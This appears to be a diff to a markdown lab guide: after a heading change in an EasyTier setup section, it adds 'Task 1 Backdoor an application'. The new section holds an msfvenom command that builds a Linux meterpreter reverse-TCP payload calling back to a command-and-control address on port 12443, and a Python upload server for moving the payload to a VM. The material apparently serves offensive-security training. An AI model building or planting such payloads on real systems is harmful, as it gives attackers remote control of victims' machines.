@@ -1,4 +1,4 @@
-# Setting up EasyTier
+# Prep Setting up EasyTier
 
 **Download from the EasyTier Github releases page 
 
@@ -41,3 +41,18 @@ You should now be able to SSH to your machine
 
 ---
 
+# Task 1 Backdoor an application 
+
+Creating the package, on our linux box we are going to use MSF venom 
+
+```
+# The Windows lab used -f exe. On Linux, use -f elf.
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=C2_PORT -f elf -o backdoor
+```
+- I will be using 12443
+
+**Now you can start up your python server and transfer it to your VM**
+
+```
+python3 -m uploadserver 8000
+```
